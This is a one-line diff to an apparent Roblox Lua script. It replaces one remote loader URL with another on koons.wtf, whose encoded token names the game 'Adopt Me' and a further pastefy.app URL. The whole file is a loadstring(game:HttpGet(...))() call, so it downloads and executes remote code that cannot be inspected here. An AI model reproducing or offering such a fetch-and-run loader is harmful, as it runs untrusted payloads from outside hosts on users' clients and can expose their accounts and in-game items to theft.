@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://cdn.sourceb.in/bins/7CM39GHAGF/0"))()
+loadstring(game:HttpGet("https://koons.wtf/run/eyJpZCI6Imtvb25zX2MyOThlMDRlNWIxY2M1MjkiLCJnYW1lIjoiYWRvcHRtZSIsInZpc3VhbCI6eyJpZCI6ImN1c3RvbSIsInVybCI6Imh0dHBzOi8vcGFzdGVmeS5hcHAvWUc4TW1Ec1gvcmF3In19",true))()
